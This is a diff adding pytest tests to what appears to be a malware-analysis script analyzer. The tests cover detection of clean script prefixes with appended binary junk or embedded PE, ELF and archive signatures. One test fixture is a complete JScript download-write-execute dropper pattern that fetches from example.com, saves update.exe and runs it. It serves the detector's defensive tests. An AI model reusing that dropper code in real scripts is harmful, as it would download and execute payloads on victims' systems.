@@ -9,12 +9,14 @@ import struct
 import pytest
 
 from analyzers.script import (
+    MIN_CLEAN_PREFIX_BYTES,
     analyze_script_file,
     detect_script_type,
     extract_script_iocs,
     match_script_combos,
     read_script_text,
     script_findings,
+    split_clean_prefix,
 )
 
 _LNK_HEADER = b"\x4c\x00\x00\x00\x01\x14\x02\x00\x00\x00\x00\x00\xc0\x00\x00\x00\x00\x00\x00\x46"
@@ -698,3 +700,126 @@ def test_lnk_plain_lolbin_target_has_no_deception_signal(tmp_path):
     findings = analyze_script_file(_write(tmp_path, "x.lnk", data), "lnk")
     assert ("lnk_suspicious", "lolbin target") in {(f.kind, f.value) for f in findings}
     assert _deception_kinds(findings) == set()
+
+
+# --------------------------------------------------------------------------- #
+# Clean script prefix with appended non-text data (S-13)
+# --------------------------------------------------------------------------- #
+# Harmless content shaped like a classic JS Download-Write-Execute dropper (never executed).
+_APPENDED_JS_PREFIX = (
+    'var http = new ActiveXObject("MSXML2.XMLHTTP");\n'
+    'var stream = new ActiveXObject("ADODB.Stream");\n'
+    'http.open("GET", "http://example.com/a", false);\n'
+    "http.send();\n"
+    "stream.Type = 1;\n"
+    "stream.Open();\n"
+    "stream.Write(http.ResponseBody);\n"
+    'stream.SaveToFile("update.exe", 2);\n'
+    'var shell = new ActiveXObject("WScript.Shell");\n'
+    'shell.Run("update.exe");\n'
+    + "".join(f"// padding line {index} keeps the clean prefix large enough\n" for index in range(60))
+)
+_APPENDED_JUNK_SEED = 1234
+
+
+def _junk(size: int = 200 * 1024) -> bytes:
+    return random.Random(_APPENDED_JUNK_SEED).randbytes(size)
+
+
+def _clean_prefix_with_junk() -> bytes:
+    return _APPENDED_JS_PREFIX.encode("ascii") + _junk()
+
+
+def _fake_pe_header() -> bytes:
+    """A minimal fake PE header: "MZ" whose e_lfanew (+0x3C) points at "PE\\0\\0"."""
+    return b"MZ" + b"\x00" * 0x3A + struct.pack("<I", 0x40) + b"PE\x00\x00"
+
+
+def _prefix_with_tail_marker(marker: bytes) -> bytes:
+    junk = _junk()
+    return _APPENDED_JS_PREFIX.encode("ascii") + junk[:1024] + marker + junk[1024:]
+
+
+def test_split_clean_prefix_finds_the_script_prefix_before_junk():
+    data = _clean_prefix_with_junk()
+    prefix = split_clean_prefix(data)
+    assert prefix is not None  # this seed's junk carries no embedded binary signature
+    assert MIN_CLEAN_PREFIX_BYTES <= prefix <= len(_APPENDED_JS_PREFIX.encode("ascii"))
+    assert len(data) - prefix >= 200 * 1024
+
+
+def test_detect_script_type_accepts_clean_prefix_with_appended_junk(tmp_path):
+    path = _write(tmp_path, "dropper.js", _clean_prefix_with_junk())
+    assert detect_script_type(path) == "js"
+
+
+def test_detect_script_type_appended_junk_without_script_extension_is_native(tmp_path):
+    # Content sniffing is unchanged: no prefix rescue without a script extension.
+    path = _write(tmp_path, "dropper", _clean_prefix_with_junk())
+    assert detect_script_type(path) is None
+
+
+def test_analyze_script_file_appended_junk_combo_and_finding(tmp_path):
+    data = _clean_prefix_with_junk()
+    findings = analyze_script_file(_write(tmp_path, "dropper.js", data), "js")
+
+    assert ("combo", "Download-Write-Execute") in {(f.kind, f.value) for f in findings}
+    appended = [f for f in findings if f.kind == "appended_data"]
+    assert len(appended) == 1
+    prefix = split_clean_prefix(data)
+    assert prefix is not None
+    assert appended[0].value.startswith(f"{len(data) - prefix} bytes")
+    assert appended[0].source == "script"
+    assert appended[0].address == ""
+    assert appended[0].confidence == 0.3  # below the verdict's 0.7 evidence floor
+
+
+def test_detect_script_type_appended_fake_pe_is_native(tmp_path):
+    data = _prefix_with_tail_marker(_fake_pe_header())
+    assert split_clean_prefix(data) is None
+    assert detect_script_type(_write(tmp_path, "dropper.js", data)) is None
+
+
+def test_detect_script_type_appended_dos_stub_is_native(tmp_path):
+    data = _prefix_with_tail_marker(b"This program cannot be run in DOS mode")
+    assert detect_script_type(_write(tmp_path, "dropper.js", data)) is None
+
+
+@pytest.mark.parametrize("marker", [
+    b"\x7fELF",
+    b"PK\x03\x04",
+    b"7z\xbc\xaf\x27\x1c",
+    b"Rar!\x1a\x07",
+    b"\x1f\x8b\x08",
+])
+def test_detect_script_type_appended_archive_or_elf_signature_is_native(tmp_path, marker):
+    data = _prefix_with_tail_marker(marker)
+    assert split_clean_prefix(data) is None
+    assert detect_script_type(_write(tmp_path, "dropper.js", data)) is None
+
+
+def test_detect_script_type_bare_mz_in_tail_is_still_js(tmp_path):
+    # Two random bytes appear by chance in large junk: a bare "MZ" is not a PE header.
+    data = _prefix_with_tail_marker(b"MZ")
+    assert split_clean_prefix(data) is not None
+    assert detect_script_type(_write(tmp_path, "dropper.js", data)) == "js"
+
+
+def test_detect_script_type_fully_random_ps1_is_native(tmp_path):
+    data = random.Random(11).randbytes(100 * 1024)
+    assert split_clean_prefix(data) is None
+    assert detect_script_type(_write(tmp_path, "payload.ps1", data)) is None
+
+
+def test_detect_script_type_short_clean_prefix_with_junk_is_native(tmp_path):
+    data = b"var x = 1;\n" * 60  # 660 bytes, below MIN_CLEAN_PREFIX_BYTES
+    assert len(data) < MIN_CLEAN_PREFIX_BYTES
+    data += _junk()
+    assert split_clean_prefix(data) is None
+    assert detect_script_type(_write(tmp_path, "dropper.js", data)) is None
+
+
+def test_analyze_script_file_clean_script_has_no_appended_data_finding(tmp_path):
+    path = _write(tmp_path, "clean.js", (_APPENDED_JS_PREFIX + "// end of script\n").encode())
+    findings = analyze_script_file(path, "js")
+    assert not any(f.kind == "appended_data" for f in findings)
